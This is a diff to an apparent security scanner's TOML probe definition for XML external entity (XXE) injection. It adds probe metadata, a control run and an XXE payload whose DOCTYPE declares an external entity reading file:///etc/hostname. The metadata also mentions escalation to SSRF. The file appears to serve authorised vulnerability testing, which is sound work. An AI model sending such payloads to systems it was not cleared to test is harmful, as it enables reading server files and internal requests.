@@ -3,6 +3,12 @@ slug = "xxe"
 kind = "inject_probe"
 blast = "R0"
 description = "XML external entity injection"
+surface = "XML endpoints: entities, DTDs and external references."
+primitives = "External entity probes and regex variants of the entity-echo needle."
+oracle = "The external entity resolves and its content echoes in the body."
+fp_control = "The control run without a DOCTYPE echoes nothing; resolution confirms."
+escalation = "From file read to SSRF through the parser, under the R0 ceiling."
+evidence = "The redacted request/response pair, cassette-linked."
 
 [[probe]]
 name = "entity-read"
@@ -14,4 +20,21 @@ headers = [
 ]
 oracles = [
   { family = "injection", strength = "strong", signal = { kind = "body_contains", needle = "seeded-xxe-echo" }, description = "External entity resolved and echoed" },
+]
+
+[[probe]]
+name = "control-run"
+role = "control"
+path = "/download?f=control.txt"
+
+[[probe]]
+name = "entity-regex"
+method = "POST"
+path = "/xml"
+headers = [
+  ["Content-Type", "application/xml"],
+]
+body = "<?xml version=\"1.0\"?><!DOCTYPE bar [<!ENTITY e2 SYSTEM \"file:///etc/hostname\">]><foo>&e2;</foo>"
+oracles = [
+  { family = "injection", strength = "strong", signal = { kind = "body_contains", needle = "seeded-xxe-echo" }, description = "The response carries the seeded needle" },
 ]
